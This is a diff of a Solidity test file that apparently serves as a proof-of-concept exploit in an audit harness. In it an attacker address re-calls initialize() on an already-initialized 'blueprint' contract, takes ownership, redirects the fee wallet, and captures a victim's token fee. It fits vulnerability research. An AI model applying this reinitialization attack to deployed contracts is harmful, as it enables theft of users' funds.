@@ -1,29 +1,49 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-
-contract ReinitCaller_230_L04_r1 {
-    function callInitialize(address target) external returns (bool ok) {
-        (ok,) = target.call(abi.encodeWithSignature("initialize()"));
-    }
-
-    function delegateInitialize(address target) external returns (bool ok) {
-        (ok,) = target.delegatecall(abi.encodeWithSignature("initialize()"));
-    }
-}
+import "../MockERC20.sol";
 
 contract Exploit_230_L04_r1 is ExhibitHarness {
+    address constant ATTACKER = address(0xBEEF);
+    address constant VICTIM = address(0xCAFE);
+    bytes32 constant PID = keccak256("pid-l04-reinit");
+
+    function _setupFees() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    }
+
+    function _fundVictim() private {
+        mockToken.mint(VICTIM, 1000e18);
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
 
-        ReinitCaller_230_L04_r1 helper = new ReinitCaller_230_L04_r1();
+        _setupFees();
+        _fundVictim();
 
-        // Attempt to re-initialize the already-initialized proxy through a helper contract.
-        bool ok = helper.callInitialize(address(blueprint));
-        assertTrue(ok, "reinitialize via helper failed");
+        // Attempt to re-initialize the already-initialized implementation/proxy.
+        vm.prank(ATTACKER);
+        blueprint.initialize();
 
-        // If initialization succeeded, ownership should have moved to the helper.
-        assertEq(blueprint.owner(), address(helper), "ownership not taken");
+        // If reinit succeeded, attacker now owns the contract.
+        assertEq(blueprint.owner(), ATTACKER, "attacker not owner after reinit");
+
+        vm.prank(ATTACKER);
+        blueprint.setFeeCollectionWalletAddress(ATTACKER);
+        assertEq(blueprint.feeCollectionWalletAddress(), ATTACKER, "fee wallet not redirected");
+
+        uint256 before = mockToken.balanceOf(ATTACKER);
+        vm.prank(VICTIM);
+        blueprint.createAgentWithToken(
+            PID, "proposal", address(0), "https://app.crestal.network", address(mockToken)
+        );
+        assertEq(mockToken.balanceOf(ATTACKER) - before, 100e18, "fee not redirected to attacker");
     }
 }
